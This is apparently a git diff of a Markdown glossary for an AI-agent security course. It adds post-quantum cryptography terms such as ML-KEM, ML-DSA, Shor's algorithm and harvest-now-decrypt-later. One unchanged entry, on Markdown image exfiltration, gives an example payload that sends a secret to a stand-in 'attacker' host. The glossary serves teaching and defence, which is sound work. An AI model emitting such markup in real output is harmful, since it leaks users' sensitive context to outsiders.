@@ -5,7 +5,7 @@
 
 ## TL;DR
 
-Clear, plain-English definitions of **140+ essential terms** spanning beginner `🟢 101` foundations, `🟡 201` engineering protocols/attacks/governance, and `🔴 301` advanced isolation — every entry linked directly to its **canonical chapter**.
+Clear, plain-English definitions of **150+ essential terms** spanning beginner `🟢 101` foundations, `🟡 201` engineering protocols/attacks/governance, and `🔴 301` advanced isolation — every entry linked directly to its **canonical chapter**.
 
 ## 🧠 Everyday analogy
 
@@ -65,6 +65,7 @@ Every section of this glossary bridges classic security vocabulary directly to m
 
 - **CaMeL** `[Def · 🔴 301]`: *Defeating Prompt Injections by Design* — capability-based architecture isolating a privileged code planner, a tool-less quarantined reader, and capability-tagged data ([K07](../07-defenses/techniques/K07-camel.md), [D03](../07-defenses/patterns/D03-capability-ifc-agents.md), [L18](../labs/L18-build-mini-camel/README.md)).
 - **Canary token / Honeytoken** `[Def · 🟢 101]`: Decoy synthetic API key, record, or URL with zero legitimate uses whose touch emits a near-zero false-positive alert ([F20](../01-security-fundamentals/F20-logging-detection-ir.md), [K24](../07-defenses/techniques/K24-canary-tokens.md), [L21](../labs/L21-canary-detection/README.md)).
+- **CBOM / Crypto-agility** `[Gov · 🟡 201]`: Cryptographic Bill of Materials inventorying keys, certificates, and protocols plus the architecture to swap algorithms cleanly (`RSA` → `ML-DSA`) without rewrites ([F23](../01-security-fundamentals/F23-post-quantum-cryptography.md), [D14](../07-defenses/operating/D14-ai-supply-chain-program.md)).
 - **CIA triad** `[Fnd · 🟢 101]`: Confidentiality (only authorized readers), Integrity (untampered data/actions), Availability (usable under abuse) ([F03](../01-security-fundamentals/F03-cia-aaa.md)).
 - **CIBA (Client-Initiated Backchannel Authentication)** `[MCP · 🔴 301]`: Out-of-band decoupled OAuth push flow for out-of-session user step-up approval ([D06](../07-defenses/patterns/D06-human-in-the-loop.md), [S08](../08-system-design/S08-mcp-gateway.md)).
 - **CISA KEV** `[Fnd · 🟢 101]`: Catalog of Known Exploited Vulnerabilities actively abused in the wild ([F02](../01-security-fundamentals/F02-vulnerability-ecosystem.md)).
@@ -83,6 +84,7 @@ Every section of this glossary bridges classic security vocabulary directly to m
 
 - **Data poisoning** `[Atk · 🟢 101]`: Manipulating training corpora, fine-tuning data, RAG stores, or preference labels before inference to corrupt behavior or plant trigger backdoors ([P01](../02-how-ai-and-agents-work/P01-ml-in-10-minutes.md), [M02](../05-classic-ml-attacks/M02-data-poisoning-backdoors.md)).
 - **Data-Flow Diagram (DFD)** `[Fnd · 🟢 101]`: Diagram showing external entities, processes, data stores, flows, and red dashed **trust boundaries** ([F04](../01-security-fundamentals/F04-trust-boundaries-dfd.md), [P11](../02-how-ai-and-agents-work/P11-trust-boundaries-in-ai-systems.md)).
+- **Deep-learning side-channel attack (`DL-SCA`)** `[Atk · 🔴 301]`: Using neural networks on power or electromagnetic traces to extract secret keys from PQC hardware/software implementations ([F23](../01-security-fundamentals/F23-post-quantum-cryptography.md)).
 - **Defense in depth** `[Fnd · 🟢 101]`: Layering independent controls across prompt, policy gate, identity, sandbox, egress, and monitoring so single bypasses don't cause breaches ([F06](../01-security-fundamentals/F06-secure-design-principles.md), [D01](../07-defenses/patterns/D01-defense-in-depth-stack.md)).
 - **Denial of wallet** `[Atk · 🟢 101]`: Abuse triggering runaway token/API/tool loops to exhaust compute budgets (`LLM10:2025`) ([A21](../04-attack-classes/A21-unbounded-consumption/README.md), [K23](../07-defenses/techniques/K23-budgets-loop-breakers.md), [L19](../labs/L19-denial-of-wallet/README.md)).
 - **Deterministic vs. probabilistic** `[AI · 🟢 101]`: Deterministic code enforces fixed rules (`0%` bypass without bugs); probabilistic models/classifiers always leave an adaptive bypass tail ([T02](../03-why-ai-breaks-security/T02-model-is-not-a-boundary.md)).
@@ -115,11 +117,14 @@ Every section of this glossary bridges classic security vocabulary directly to m
 ### G
 
 - **GHSA (GitHub Security Advisory)** `[Fnd · 🟢 101]`: Repository or package advisory ID (`GHSA-xxxx-xxxx-xxxx`) ([F02](../01-security-fundamentals/F02-vulnerability-ecosystem.md)).
+- **Grover's algorithm** `[Fnd · 🟡 201]`: Quantum search algorithm providing a quadratic speedup against brute-force search — halving effective symmetric key bits (`AES-256` retains strong margin) ([F23](../01-security-fundamentals/F23-post-quantum-cryptography.md)).
 
 ### H
 
+- **Harvest now, decrypt later (`HNDL`)** `[Atk · 🟢 101]`: Adversaries intercepting and storing encrypted traffic today (`corpora`, `weights`, `WORM logs`) to decrypt years later with a fault-tolerant quantum computer ([F23](../01-security-fundamentals/F23-post-quantum-cryptography.md), [D15](../07-defenses/operating/D15-data-governance.md)).
 - **Hashing vs. Encryption vs. Signing** `[Fnd · 🟢 101]`: Hashing verifies fixed integrity (`one-way SHA-256`); encryption hides confidentiality reversibly (`AES-GCM`); signing proves authenticity & integrity via asymmetric private keys (`Ed25519` / `ECDSA`) ([F18](../01-security-fundamentals/F18-crypto-secrets.md)).
 - **HNSW (Hierarchical Navigable Small World)** `[AI · 🟡 201]`: Fast approximate nearest-neighbor graph index used in vector databases; susceptible to recall collapse under selective ACL filters ([P04](../02-how-ai-and-agents-work/P04-embeddings-and-rag.md), [S04](../08-system-design/S04-enterprise-rag.md)).
+- **HQC (Hamming Quasi-Cyclic)** `[Fnd · 🟡 201]`: Code-based post-quantum key encapsulation backup selected by NIST in March 2025 to diversify away from lattice-only assumptions ([F23](../01-security-fundamentals/F23-post-quantum-cryptography.md)).
 
 ### I
 
@@ -152,6 +157,8 @@ Every section of this glossary bridges classic security vocabulary directly to m
 - **Markdown image exfiltration** `[Atk · 🟢 101]`: Hijacked model emits `![alt](https://attacker/?secret=...)` causing the victim's client to auto-fetch and leak sensitive context ([A05](../04-attack-classes/A05-exfiltration-channels/README.md), [K21](../07-defenses/techniques/K21-safe-rendering.md), [L03](../labs/L03-markdown-image-exfil/README.md)).
 - **MCP (Model Context Protocol)** `[MCP · 🟡 201]`: Open JSON-RPC protocol linking AI hosts to external tool, resource, and prompt servers ([P07](../02-how-ai-and-agents-work/P07-model-context-protocol.md), [D07](../07-defenses/patterns/D07-securing-mcp.md)).
 - **MITRE ATLAS** `[Gov · 🟡 201]`: Adversarial Threat Landscape for Artificial-Intelligence Systems matrix (`AML.Txxxx`) ([F05](../01-security-fundamentals/F05-threat-modeling.md), [004](../00-start-here/004-rosetta-stone-crosswalk.md)).
+- **ML-DSA (`FIPS 204`)** `[Fnd · 🟡 201]`: Module-Lattice-Based Digital Signature Algorithm (formerly `CRYSTALS-Dilithium`) standardized by NIST for post-quantum authentication and signing ([F23](../01-security-fundamentals/F23-post-quantum-cryptography.md), [K25](../07-defenses/techniques/K25-safe-model-formats.md)).
+- **ML-KEM (`FIPS 203`)** `[Fnd · 🟡 201]`: Module-Lattice-Based Key-Encapsulation Mechanism (formerly `CRYSTALS-Kyber`) used in hybrid TLS `X25519MLKEM768` (`RFC 10024`) to stop `HNDL` ([F23](../01-security-fundamentals/F23-post-quantum-cryptography.md)).
 - **Model extraction (theft)** `[Atk · 🟢 101]`: Cloning proprietary weights or surrogate decision boundaries via systematic queries (`M04`) or exposed storage ([P01](../02-how-ai-and-agents-work/P01-ml-in-10-minutes.md), [M04](../05-classic-ml-attacks/M04-model-theft-extraction.md)).
 - **mTLS (Mutual TLS)** `[Fnd · 🟡 201]`: Bi-directional TLS where both client and server verify each other's X.509 cryptographic workload certificates ([F07](../01-security-fundamentals/F07-authentication.md), [D10](../07-defenses/patterns/D10-agent-identity.md)).
 
@@ -175,6 +182,7 @@ Every section of this glossary bridges classic security vocabulary directly to m
 - **Pickle deserialization (`CWE-502`)** `[Atk · 🟢 101]`: Python serialization format that executes arbitrary code (`__reduce__`) upon loading untrusted model files ([F12](../01-security-fundamentals/F12-injection-family-tree.md), [K25](../07-defenses/techniques/K25-safe-model-formats.md), [B12](../06-breach-anatomies/B12-deserialization-never-died.md)).
 - **PKCE (`RFC 7636`)** `[MCP · 🟡 201]`: Proof Key for Code Exchange preventing authorization code interception on public/MCP clients ([F09](../01-security-fundamentals/F09-oauth-oidc.md)).
 - **PoC (Proof of Concept)** `[Fnd · 🟢 101]`: Minimal safe demonstration proving a vulnerability is real without causing production harm ([F01](../01-security-fundamentals/F01-security-vocabulary.md)).
+- **Post-quantum cryptography (PQC)** `[Fnd · 🟡 201]`: Asymmetric cryptographic algorithms (lattices, hashes, error-correcting codes) designed to resist both classical and quantum computers ([F23](../01-security-fundamentals/F23-post-quantum-cryptography.md), [D16](../07-defenses/operating/D16-standards-map.md)).
 - **Prompt injection** `[Atk · 🟢 101]`: Crafting inputs or data that steer an LLM to treat untrusted text as instructions ([T01](../03-why-ai-breaks-security/T01-code-data-collapse.md), [A01](../04-attack-classes/A01-direct-prompt-injection/README.md)).
 - **Psychological acceptability** `[Fnd · 🟢 101]`: Security controls must stay intuitive enough that humans don't bypass them via YOLO modes ([F06](../01-security-fundamentals/F06-secure-design-principles.md), [F21](../01-security-fundamentals/F21-human-factors.md)).
 
@@ -203,7 +211,9 @@ Every section of this glossary bridges classic security vocabulary directly to m
 - **Secret brokering** `[Def · 🟢 101]`: Holding API credentials exclusively in an outer proxy/vault so raw keys never enter `.env` files, context windows, or agent tool sandboxes ([F18](../01-security-fundamentals/F18-crypto-secrets.md), [K19](../07-defenses/techniques/K19-secret-brokering.md), [L20](../labs/L20-secrets-in-context/README.md)).
 - **Self-protection of the TCB (`Trusted Computing Base`)** `[Def · 🟡 201]`: Preventing a constrained agent from editing its own security settings, hooks, or MCP config ([F11](../01-security-fundamentals/F11-reference-monitors-toctou.md), [A10](../04-attack-classes/A10-agent-config-tampering/README.md), [B05](../06-breach-anatomies/B05-agent-edits-own-guardrails.md)).
 - **Separation of privilege** `[Fnd · 🟢 101]`: Requiring multiple independent conditions (`two-person rule`, `MFA`, explicit approval + policy) before sensitive mutations proceed ([F06](../01-security-fundamentals/F06-secure-design-principles.md), [D06](../07-defenses/patterns/D06-human-in-the-loop.md)).
+- **Shor's algorithm** `[Fnd · 🟡 201]`: Quantum algorithm breaking integer factorization (`RSA`) and discrete logarithms (`ECDSA`, `EdDSA`, `ECDH`) in polynomial time on a fault-tolerant quantum computer ([F23](../01-security-fundamentals/F23-post-quantum-cryptography.md)).
 - **SIEM (Security Information and Event Management)** `[Gov · 🟢 101]`: Central log aggregation and alerting platform correlating security events across harnesses, networks, and identity providers ([F20](../01-security-fundamentals/F20-logging-detection-ir.md), [K30](../07-defenses/techniques/K30-observability.md)).
+- **SLH-DSA (`FIPS 205`)** `[Fnd · 🟡 201]`: Stateless Hash-Based Digital Signature Algorithm (formerly `SPHINCS+`), providing a conservative non-lattice signature backup ([F23](../01-security-fundamentals/F23-post-quantum-cryptography.md)).
 - **Slopsquatting** `[Atk · 🟡 201]`: Registering package names frequently hallucinated by LLMs to distribute malware when developers or agents install them ([A15](../04-attack-classes/A15-package-hallucination/README.md), [D14](../07-defenses/operating/D14-ai-supply-chain-program.md), [L23](../labs/L23-slopsquatting-mirror/README.md)).
 - **SLSA / SBOM / Sigstore** `[Gov · 🟡 201]`: Supply-chain frameworks providing artifact provenance (`SLSA`), dependency inventories (`SBOM`), and cryptographic keyless signatures (`Sigstore`) ([F19](../01-security-fundamentals/F19-supply-chain.md), [D14](../07-defenses/operating/D14-ai-supply-chain-program.md)).
 - **Social engineering** `[Atk · 🟢 101]`: Manipulating human psychology (`urgency`, `authority`, fake UI framing) to trick users into approving unsafe actions or revealing credentials ([F21](../01-security-fundamentals/F21-human-factors.md), [A20](../04-attack-classes/A20-human-agent-trust/README.md)).
